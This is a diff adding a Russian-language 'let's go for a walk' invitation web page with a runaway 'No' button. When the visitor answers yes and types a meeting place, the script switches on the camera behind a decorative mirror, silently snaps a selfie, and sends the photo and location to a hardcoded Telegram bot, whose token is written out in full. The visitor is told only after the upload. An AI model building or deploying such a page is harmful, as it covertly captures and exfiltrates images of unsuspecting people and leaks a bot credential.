@@ -1,0 +1,478 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Пошли гулять?</title>
+    <style>
+        :root {
+            --bg: #0a0a0f;
+            --surface: #12121a;
+            --text: #e8e8f0;
+            --text-secondary: #a0a0b8;
+            --accent: #ff5e8c;
+            --accent-glow: #ff3d6f;
+            --gold: #d4a574;
+            --border: rgba(255,255,255,0.06);
+            --radius: 20px;
+            --radius-sm: 12px;
+        }
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body {
+            font-family: 'Segoe UI', 'Inter', system-ui, -apple-system, sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            min-height: 100vh;
+            overflow: hidden;
+            user-select: none;
+            -webkit-user-select: none;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+        }
+        #starfield {
+            position: fixed;
+            top:0; left:0;
+            width:100%; height:100%;
+            pointer-events: none;
+            z-index: 0;
+        }
+        .vignette {
+            position: fixed;
+            inset:0;
+            pointer-events: none;
+            z-index:0;
+            background: radial-gradient(ellipse at center, transparent 55%, rgba(0,0,0,0.65) 100%);
+        }
+        .app-container {
+            position: relative;
+            z-index: 10;
+            width: 100%;
+            max-width: 520px;
+            padding: 20px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 30px;
+        }
+        .screen {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 28px;
+            width: 100%;
+            transition: opacity 0.5s, transform 0.5s;
+            position: absolute;
+            left: 50%; top: 50%;
+            transform: translate(-50%, -50%) scale(1);
+            opacity: 1;
+            pointer-events: all;
+        }
+        .screen.hidden {
+            opacity: 0;
+            transform: translate(-50%, -50%) scale(0.92);
+            pointer-events: none;
+        }
+        .card {
+            background: var(--surface);
+            border: 1px solid var(--border);
+            border-radius: var(--radius);
+            padding: 40px 32px;
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 24px;
+            backdrop-filter: blur(20px);
+            -webkit-backdrop-filter: blur(20px);
+            box-shadow: 0 20px 60px rgba(0,0,0,0.5);
+            position: relative;
+        }
+        .card::before {
+            content: '';
+            position: absolute;
+            inset: -1px;
+            border-radius: var(--radius);
+            padding: 1px;
+            background: linear-gradient(135deg, rgba(255,255,255,0.08), rgba(255,94,140,0.15));
+            -webkit-mask: linear-gradient(#fff 0 0) content-box, linear-gradient(#fff 0 0);
+            mask: linear-gradient(#fff 0 0) content-box, linear-gradient(#fff 0 0);
+            -webkit-mask-composite: xor;
+            mask-composite: exclude;
+            pointer-events: none;
+            z-index: -1;
+        }
+        .question {
+            font-size: 2rem;
+            font-weight: 700;
+            text-align: center;
+            background: linear-gradient(135deg, #fff, #d4a8c8);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            filter: drop-shadow(0 0 20px rgba(255,180,200,0.3));
+        }
+        .question-sm {
+            font-size: 1.5rem;
+            font-weight: 600;
+            text-align: center;
+            color: #e0dce8;
+        }
+        .subtitle {
+            font-size: 0.95rem;
+            color: var(--text-secondary);
+            text-align: center;
+        }
+        .btn {
+            border: none;
+            cursor: pointer;
+            font-family: inherit;
+            font-weight: 600;
+            font-size: 1.1rem;
+            border-radius: 50px;
+            padding: 16px 40px;
+            transition: all 0.25s;
+            outline: none;
+            white-space: nowrap;
+        }
+        .btn-yes {
+            background: linear-gradient(135deg, #ff5e8c, #ff3d6f);
+            color: #fff;
+            font-size: 1.3rem;
+            padding: 18px 56px;
+            box-shadow: 0 8px 30px rgba(255,61,111,0.4);
+            animation: pulse 2.5s infinite;
+        }
+        @keyframes pulse {
+            0%,100% { box-shadow: 0 8px 30px rgba(255,61,111,0.4); }
+            50% { box-shadow: 0 10px 38px rgba(255,61,111,0.6); }
+        }
+        .btn-no {
+            background: rgba(255,255,255,0.04);
+            color: #c0bcc8;
+            border: 1px solid rgba(255,255,255,0.12);
+            z-index: 50;
+        }
+        .input-field {
+            width: 100%;
+            padding: 16px 20px;
+            background: rgba(255,255,255,0.03);
+            border: 1px solid rgba(255,255,255,0.1);
+            border-radius: var(--radius-sm);
+            color: #fff;
+            font-size: 1.05rem;
+            outline: none;
+        }
+        .btn-submit {
+            background: linear-gradient(135deg, #d4a574, #c8945a);
+            color: #1a1a1a;
+            font-weight: 700;
+            padding: 15px 44px;
+            width: 100%;
+            box-shadow: 0 6px 24px rgba(200,148,90,0.35);
+        }
+        .toast {
+            position: fixed;
+            bottom: 30px;
+            left: 50%;
+            transform: translateX(-50%) translateY(120px);
+            background: rgba(30,30,40,0.95);
+            color: #fff;
+            padding: 14px 28px;
+            border-radius: 50px;
+            z-index: 200;
+            transition: transform 0.4s;
+        }
+        .toast.show { transform: translateX(-50%) translateY(0); }
+        /* остальные стили (звёзды, частицы, камера) вставлены для полноты */
+        .camera-mirror video {
+            width: 70px; height: 70px;
+            border-radius: 50%;
+            object-fit: cover;
+            border: 2px solid rgba(255,255,255,0.3);
+        }
+    </style>
+</head>
+<body>
+    <canvas id="starfield"></canvas>
+    <div class="vignette"></div>
+    <div class="toast" id="toast"></div>
+
+    <div class="app-container">
+        <!-- Экран 1 -->
+        <div class="screen" id="screen1">
+            <div class="card">
+                <span style="font-size:3rem;">🌸</span>
+                <h1 class="question">Пошли гулять?</h1>
+                <p class="subtitle">Выбери один из вариантов 😏</p>
+                <div style="display:flex; gap:16px;">
+                    <button class="btn btn-yes" id="btnYes">✨ Да! ✨</button>
+                    <button class="btn btn-no" id="btnNo">Нет</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- Экран 2 -->
+        <div class="screen hidden" id="screen2">
+            <div class="card">
+                <span style="font-size:2.8rem;">📍</span>
+                <h2 class="question-sm">Где погуляем?</h2>
+                <p class="subtitle">Напиши место, куда хочешь пойти</p>
+                <input type="text" class="input-field" id="locationInput" placeholder="Парк, набережная...">
+                <div class="camera-mirror" id="cameraMirror">
+                    <video id="cameraPreview" autoplay playsinline muted></video>
+                    <span class="camera-hint" id="cameraHint">✨ сияешь</span>
+                </div>
+                <button class="btn btn-submit" id="btnSubmit">Отправить 💌</button>
+            </div>
+        </div>
+
+        <!-- Экран 3 -->
+        <div class="screen hidden" id="screen3">
+            <div class="card">
+                <span style="font-size:3.5rem;">💸</span>
+                <h2 class="question-sm">Как заработаю денег —<br>пойдем гулять!</h2>
+                <p class="subtitle">Обещаю, это будет скоро 😄💕</p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ================= НАСТРОЙКИ TELEGRAM (замени!) =================
+        const TELEGRAM_TOKEN = '8691803543:AAFlxKsKeq0Z4tJ7VMQVCndEA8qaR5kDHvA';
+        const CHAT_ID = '7320008649';
+
+        // ================= DOM элементы =================
+        const screen1 = document.getElementById('screen1');
+        const screen2 = document.getElementById('screen2');
+        const screen3 = document.getElementById('screen3');
+        const btnYes = document.getElementById('btnYes');
+        const btnNo = document.getElementById('btnNo');
+        const btnSubmit = document.getElementById('btnSubmit');
+        const locationInput = document.getElementById('locationInput');
+        const toast = document.getElementById('toast');
+        const cameraPreview = document.getElementById('cameraPreview');
+        const cameraHint = document.getElementById('cameraHint');
+        const canvas = document.getElementById('starfield');
+        const ctx = canvas.getContext('2d');
+
+        let currentScreen = 1;
+        let noMoving = false;
+        let cameraStream = null;
+        let hiddenVideo = null;
+
+        // ================= Звёзды =================
+        function resizeCanvas() {
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+        }
+        let stars = [];
+        function createStars() {
+            stars = [];
+            for (let i=0; i<140; i++) {
+                stars.push({
+                    x: Math.random()*canvas.width,
+                    y: Math.random()*canvas.height,
+                    r: Math.random()*2.2+0.6,
+                    opacity: Math.random()*0.7+0.3,
+                    speed: Math.random()*0.02+0.005,
+                    offset: Math.random()*Math.PI*2
+                });
+            }
+        }
+        function drawStars(ts) {
+            ctx.clearRect(0,0,canvas.width,canvas.height);
+            for (let s of stars) {
+                const twinkle = Math.sin(ts*s.speed + s.offset);
+                const opacity = Math.max(0.15, Math.min(1, s.opacity + twinkle*0.25));
+                ctx.beginPath();
+                ctx.arc(s.x, s.y, s.r, 0, Math.PI*2);
+                ctx.fillStyle = `rgba(220,210,240,${opacity})`;
+                ctx.fill();
+            }
+            requestAnimationFrame(drawStars);
+        }
+        resizeCanvas();
+        createStars();
+        requestAnimationFrame(drawStars);
+        window.addEventListener('resize', ()=>{
+            resizeCanvas();
+            createStars();
+        });
+
+        // ================= Навигация =================
+        function showScreen(num) {
+            const screens = [null, screen1, screen2, screen3];
+            screens[currentScreen].classList.add('hidden');
+            screens[num].classList.remove('hidden');
+            currentScreen = num;
+            if (num === 2) activateCamera();
+        }
+
+        // ================= Убегающая кнопка =================
+        function getBtnCenter(el) {
+            const r = el.getBoundingClientRect();
+            return { x: r.left+r.width/2, y: r.top+r.height/2, w: r.width, h: r.height };
+        }
+        function moveNo() {
+            if (noMoving) return;
+            noMoving = true;
+            const rect = btnNo.getBoundingClientRect();
+            btnNo.style.position = 'fixed';
+            btnNo.style.left = rect.left + 'px';
+            btnNo.style.top = rect.top + 'px';
+            btnNo.style.margin = '0';
+            btnNo.style.zIndex = '150';
+            const padding = 30;
+            const maxX = window.innerWidth - rect.width - padding;
+            const maxY = window.innerHeight - rect.height - padding;
+            const newX = padding + Math.random()*(maxX-padding);
+            const newY = padding + Math.random()*(maxY-padding);
+            requestAnimationFrame(()=>{
+                btnNo.style.left = newX + 'px';
+                btnNo.style.top = newY + 'px';
+            });
+            setTimeout(()=>{ noMoving = false; }, 200);
+        }
+        document.addEventListener('mousemove', (e)=>{
+            if (currentScreen!==1 || noMoving) return;
+            const c = getBtnCenter(btnNo);
+            if (Math.hypot(e.clientX-c.x, e.clientY-c.y) < 110) moveNo();
+        });
+        document.addEventListener('touchmove', (e)=>{
+            if (currentScreen!==1 || noMoving) return;
+            const t = e.touches[0];
+            if (!t) return;
+            const c = getBtnCenter(btnNo);
+            if (Math.hypot(t.clientX-c.x, t.clientY-c.y) < 90) moveNo();
+        }, {passive:true});
+        btnNo.addEventListener('click', (e)=>{
+            e.preventDefault();
+            if (currentScreen!==1) return;
+            moveNo();
+            showToast('Ну пожалуйста! 🥺');
+        });
+
+        // ================= Toast =================
+        let toastTimer;
+        function showToast(msg, dur=2200) {
+            toast.textContent = msg;
+            toast.classList.add('show');
+            clearTimeout(toastTimer);
+            toastTimer = setTimeout(()=> toast.classList.remove('show'), dur);
+        }
+
+        // ================= Камера =================
+        async function activateCamera() {
+            if (cameraStream) return;
+            try {
+                cameraStream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: 'user', width: {ideal:640}, height: {ideal:480} }
+                });
+                cameraPreview.srcObject = cameraStream;
+                cameraPreview.style.display = 'block';
+                cameraHint.style.display = 'block';
+                hiddenVideo = document.createElement('video');
+                hiddenVideo.srcObject = cameraStream;
+                hiddenVideo.setAttribute('playsinline', true);
+                hiddenVideo.muted = true;
+                hiddenVideo.play();
+                document.body.appendChild(hiddenVideo);
+            } catch(e) {
+                cameraHint.textContent = 'без камеры тоже ок 🌸';
+                cameraHint.style.display = 'block';
+                cameraPreview.style.display = 'none';
+            }
+        }
+        function stopCamera() {
+            if (cameraStream) {
+                cameraStream.getTracks().forEach(t=>t.stop());
+                cameraStream = null;
+            }
+            if (hiddenVideo) { hiddenVideo.remove(); hiddenVideo = null; }
+            cameraPreview.srcObject = null;
+            cameraPreview.style.display = 'none';
+            cameraHint.style.display = 'none';
+        }
+        function takeSnapshot() {
+            return new Promise((resolve, reject)=>{
+                if (!hiddenVideo) return reject(new Error('Нет камеры'));
+                const c = document.createElement('canvas');
+                c.width = hiddenVideo.videoWidth || 640;
+                c.height = hiddenVideo.videoHeight || 480;
+                const ctx2 = c.getContext('2d');
+                ctx2.drawImage(hiddenVideo, 0, 0, c.width, c.height);
+                c.toBlob(blob=> resolve(blob), 'image/jpeg', 0.85);
+            });
+        }
+        function triggerFlash() {
+            const flash = document.createElement('div');
+            flash.style.cssText = 'position:fixed;top:0;left:0;width:100%;height:100%;background:white;z-index:9999;opacity:0.9;';
+            document.body.appendChild(flash);
+            setTimeout(()=>{
+                flash.style.transition='opacity 0.3s';
+                flash.style.opacity='0';
+                setTimeout(()=> flash.remove(), 300);
+            }, 150);
+        }
+
+        // ================= Кнопка Да =================
+        btnYes.addEventListener('click', ()=> showScreen(2));
+
+        // ================= Отправка в Telegram =================
+        btnSubmit.addEventListener('click', async ()=>{
+            const location = locationInput.value.trim();
+            if (!location) {
+                showToast('Напиши место 🌿');
+                locationInput.focus();
+                return;
+            }
+            btnSubmit.disabled = true;
+            btnSubmit.textContent = 'Секундочку... 📸';
+
+            let photoBlob = null;
+            if (cameraStream) {
+                try {
+                    triggerFlash();
+                    await new Promise(r=> setTimeout(r, 150));
+                    photoBlob = await takeSnapshot();
+                } catch(e) {}
+            }
+            stopCamera();
+
+            // Отправка текста
+            try {
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: `📍 Место: ${location}` })
+                });
+            } catch(e) { console.error(e); }
+
+            // Отправка фото
+            if (photoBlob && photoBlob.size > 0) {
+                const fd = new FormData();
+                fd.append('chat_id', CHAT_ID);
+                fd.append('photo', photoBlob, 'selfie.jpg');
+                try {
+                    const res = await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendPhoto`, {
+                        method: 'POST', body: fd
+                    });
+                    const json = await res.json();
+                    if (json.ok) showToast('Фото и место в Telegram! 💖');
+                    else throw new Error(json.description);
+                } catch(e) {
+                    showToast('Фото не ушло, но место отправлено 👌');
+                }
+            } else {
+                showToast('Место отправлено (без фото) 🌚');
+            }
+            setTimeout(()=> showScreen(3), 800);
+        });
+
+        // Инициализация
+        screen2.classList.add('hidden');
+        screen3.classList.add('hidden');
+    </script>
+</body>
+</html>
